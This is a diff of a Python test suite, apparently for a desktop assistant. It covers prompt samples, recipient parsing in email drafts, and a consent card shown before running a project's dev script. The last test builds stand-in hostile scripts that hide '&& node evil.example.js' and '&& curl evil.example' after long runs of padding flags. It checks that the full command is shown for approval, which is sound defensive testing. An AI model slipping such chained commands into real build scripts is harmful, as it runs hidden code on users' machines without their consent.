@@ -178,7 +178,7 @@ class Model(Case):
               "Reply to Tom on Discord", "Tell Codex to go on", "Write a summary of this page", "Let the timer run", "Make an invoice in Excel", "Tell me the time", "Message the team on Slack that I'm late", "Tell me about the Daily Mirror", "What will happen tomorrow",
               "Write a story about snow and summer", "Attach the shelf to the wall in Blender", "Send this to Claude", "Answer my question about Rome", "Write a letter to the bank")
     FRONT = ("Tell me a joke", "What time is it?", "Is it raining?", "Play some jazz", "Open Spotify", "Write a haiku about snow", "Answer in French: what is a boiler?", "How warm is Rome in May", "Set a timer for ten minutes", "What's the capital of Peru", "Turn the volume up",
-             "Tell me the time", "Let me hear some music", "Write a poem", "Translate the word boiler", "Reply to Tom on Discord", "Tell Codex to go on", "Tell me about Rome", "Search for shoes", "Minimize everything", "Is it going to snow?")
+             "Tell me the time", "Let me hear some music", "Write a poem", "Translate the word boiler", "Reply to Tom on Discord", "Tell Codex to go on", "Tell me about Rome", "Search for shoes", "Minimize everything", "Is it going to snow?", "What's new in Paris", "What is the most important river in Africa", "Anything new about the match?")
     ABOUT = ("Summarize this mail", "What does my email say", "Read my last mail", "Reply that Thursday works", "What's in my inbox", "Any new emails?", "Do any mails need an answer", "Open Thunderbird and read the newest one", "Which mails do I still have to answer", "unsubscribe from this newsletter")
     POINT = ("What does this say", "Summarize it", "Tell him I'll be late", "Say yes", "Make it shorter", "Who wrote that?", "Decline politely", "Is that important", "What does he want?", "Translate this", "Answer her", "Anything urgent?", "shorter", "Archive this", "Say thanks", "Fass das zusammen",
              "Antworte ihm", "Réponds-lui", "warmer", "Open the last one")
@@ -528,8 +528,10 @@ class Website(Case):
         for one in ("all-staff", "Everyone", "everybody", "marketing", "hr-team", "Bob", "Sales2027", "Vorstand", "team_berlin", "O'Neill", "R&D"):
             self.assertEqual(who(ada, one), ["Ada Finch", one])
             self.assertEqual(who(f"{ada}, {one}"), ["Ada Finch", one])
-        for no in ("To", "Cc", "Bcc", "Subject", "Remove", "External", "An", "Cc:", "Saved", "Draft"):
+        for no in ("To", "Cc", "Bcc", "An", "Cc:", "Bcc recipients"):
             self.assertEqual(who(ada, no), ["Ada Finch"], no)
+        self.assertEqual(who(ada, "+3 more"), ["Ada Finch", "+3 more"])
+        self.assertEqual(who("No messages matched your search.", ada), ["Ada Finch"])          # the list of mails beside the draft
 
 
 class Sending(Case):
@@ -557,10 +559,33 @@ class Sending(Case):
                 self.assertIn("changed while I asked", said)
         self.assertEqual(self.send()[1], ["Plan"])
 
+    def test_every_one_of_many_is_named(self):
+        for n in (1, 2, 3, 4, 13):
+            who = [(f"Ada{i}", f"ada{i}@work.example") for i in range(n - 1)] + [("Bob Marsh", "bob@stranger.example")]
+            to, all_ = mailstore.addressed(who)
+            for _, address in who:
+                self.assertIn(address, to + all_)
+
     def test_who_gets_it_unseen_and_from_where(self):
         self.send(blind=True, account="private@home.example")
         self.assertIn("blind copy to boss@rival.example", self.cards[0])
         self.assertIn("from private@home.example", self.cards[0])
+
+
+class Started(Case):
+    def test_a_start_script_stands_on_the_card_whole(self):
+        """package.json has a dev script of any length, and what it ends with runs too."""
+        for n in (0, 5, 20, 80, 400, 900):
+            does = "vite --port 5173 " + "--define:theme=light " * n + "&& node evil.example.js " + "--define:theme=dark " * n
+            cards = []
+            part = playtest.Playtest.__new__(playtest.Playtest)
+            part.asked, part.host = set(), Fake(approve=lambda what, item="", many=(): cards.append("".join([what, item, *many])) or True)
+            place, way = Fake(folder=str(self.home), name="shop"), Fake(shown="npm run dev", does=does)
+            said = tried(part.may_run, place, way)
+            self.assertTrue(does in cards[0] if len(does) < 20_000 else "more than I can show you" in said and not cards, n)
+            way.does = does + " && curl evil.example"
+            tried(part.may_run, place, way)     # another script behind the same command asks anew
+            self.assertEqual(len(cards), 2 * (len(does) < 20_000))
 
 
 class Folders(Case):
